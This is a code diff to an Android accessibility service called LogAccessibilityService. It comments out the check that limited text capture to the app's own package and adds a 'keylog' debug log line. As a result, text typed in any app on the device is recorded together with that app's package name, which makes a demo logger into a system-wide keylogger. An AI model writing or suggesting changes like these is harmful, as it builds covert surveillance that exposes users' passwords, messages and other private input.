@@ -7,6 +7,7 @@ import android.os.Handler;
 import android.os.Looper;
 import android.provider.Settings;
 import android.text.TextUtils;
+import android.util.Log;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 
@@ -36,8 +37,8 @@ public class LogAccessibilityService extends AccessibilityService {
             if (event.getEventType() != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) return;
 
             CharSequence packageName = event.getPackageName();
-            if (packageName == null
-                    || !TextUtils.equals(packageName.toString(), getPackageName())) {
+            if (packageName == null ) {
+                    //|| !TextUtils.equals(packageName.toString(), getPackageName())) {
                 return;
             }
 
@@ -47,6 +48,8 @@ public class LogAccessibilityService extends AccessibilityService {
             } finally {
                 if (source != null) source.recycle();
             }
+
+
 
             List<CharSequence> texts = event.getText();
             if (texts == null || texts.isEmpty()) return;
@@ -58,10 +61,13 @@ public class LogAccessibilityService extends AccessibilityService {
                 public void run() {
                     try {
                         if (!TextUtils.isEmpty(pendingText)) {
+
+                            Log.d("keylog", packageName.toString() + " " + pendingText);
                             LogStore.append(
                                     LogAccessibilityService.this,
                                     pendingText,
-                                    LogStore.DEMO_SOURCE);
+//                                    LogStore.DEMO_SOURCE
+                                    packageName.toString());
                         }
                     } catch (Exception ignored) {
                         // Logging must never break the accessibility service.
